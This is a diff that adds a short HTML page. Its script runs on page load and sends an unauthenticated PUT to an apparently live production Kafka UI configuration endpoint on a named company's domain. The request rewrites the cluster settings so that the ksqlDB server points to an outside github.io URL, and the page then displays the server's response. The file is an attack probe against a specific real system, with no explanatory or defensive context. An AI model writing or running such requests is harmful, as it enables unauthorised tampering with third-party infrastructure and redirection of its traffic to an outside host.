@@ -1,0 +1,13 @@
+<!doctype html><html><body><pre id="x">NOJS</pre>
+<script>
+(async()=>{
+ const out=[];
+ const body={properties:{kafka:{clusters:[{name:'x',bootstrapServers:'127.0.0.1:9092',ksqldbServer:'https://pierrexp9.github.io/html-check-1798739520'}]}}};
+ try{
+   const r=await fetch('https://kafka-manager.k8s.prod.revinate.net/api/config/validated',{method:'PUT',headers:{'Content-Type':'application/json'},body:JSON.stringify(body)});
+   out.push('STATUS '+r.status);
+   out.push((await r.text()).slice(0,2000));
+ }catch(e){out.push('ERR '+String(e));}
+ document.getElementById('x').textContent=out.join('\n');
+})();
+</script></body></html>
